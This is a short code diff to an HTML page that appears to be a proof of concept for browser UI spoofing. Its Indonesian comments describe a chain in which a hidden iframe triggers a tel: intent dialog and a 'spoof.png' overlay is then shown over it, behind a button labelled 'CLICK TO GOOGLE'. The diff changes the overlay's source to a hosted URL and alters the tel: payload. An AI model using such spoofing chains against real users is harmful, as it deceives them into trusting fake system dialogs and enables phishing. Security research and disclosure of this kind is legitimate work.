@@ -89,7 +89,7 @@
     <div id="pointerLockElement"></div>
 
     <div id="fullscreenElement">
-      <img id="spoof" style="display: none;" src="spoof.png" alt="Spoof Layer">
+      <img id="spoof" style="display: none;" src="https://fraqos.github.io/spoof/spoof.png" alt="Spoof Layer">
 
       <div class="container" id="mainContainer">
         <button id="execBtn">CLICK TO GOOGLE</button>
@@ -117,7 +117,7 @@
           // 2. Chaining Step 2: Intent URI Dispatcher (geo: schema) untuk memicu dialog sistem
           let spoofFrame = document.createElement("iframe");
           spoofFrame.style.display = "none";
-          spoofFrame.src = "tel:0,0?q=383838383838838";
+          spoofFrame.src = "tel:0,0?q=0x";
           document.body.appendChild(spoofFrame);
 
           // 3. Chaining Step 3: Instan menampilkan visual overlay spoof.png di atas konteks dialog
